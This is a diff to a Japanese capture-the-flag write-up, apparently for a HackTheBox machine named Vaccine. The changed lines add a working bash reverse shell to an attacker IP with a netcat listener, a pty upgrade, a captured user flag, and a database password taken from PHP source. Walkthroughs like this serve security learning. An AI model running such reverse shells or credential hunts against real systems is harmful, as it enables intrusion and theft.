@@ -127,31 +127,34 @@ Parameter: search (GET)
 ```
 
 シェルはとれたものの使いにくいので、下記を実行する。
-
+これでネットワークを介して、Attacker側でシェルを取れる。
 ```
 // Attacker
 $ nc -nvlp 4242
 
 // Victim
-os-shell> bash -c "bash -i >& /dev/tty/10.10.14.151/4242 0>&1"
+os-shell> bash -c "bash -i >& /dev/tcp/10.10.14.151/4242 0>&1"
+
+// Attacker
+postgres@vaccine:/var/lib/postgresql/11/main$ python3 -c'import pty;pty.spawn("/bin/bash")'
+
 ```
 
-
-
-
-
-
-
-
-
-
-
-
-
-
-
+user.txtをfindすると見つかった。
+```text
+postgres@vaccine:/var/lib/postgresql$ cat user.txt
+cat user.txt
+ec9b13ca4d6229cd5cc1e09980965bf7
+```
 
 ## 管理者権限を取得
+
+```
+postgres@vaccine:/var/www/html$ cat *.php | grep postgres
+cat *.php | grep postgres
+          $conn = pg_connect("host=localhost port=5432 dbname=carsdb user=postgres password=P@s5w0rd!");
+```
+
 
 #WinPEAS というツールをvictim上で実行すると、エスカレーションするための各種情報を表示することができる。
 実行結果のうち、赤文字になっている箇所が脆弱性があり、権限昇格できる情報とのこと。
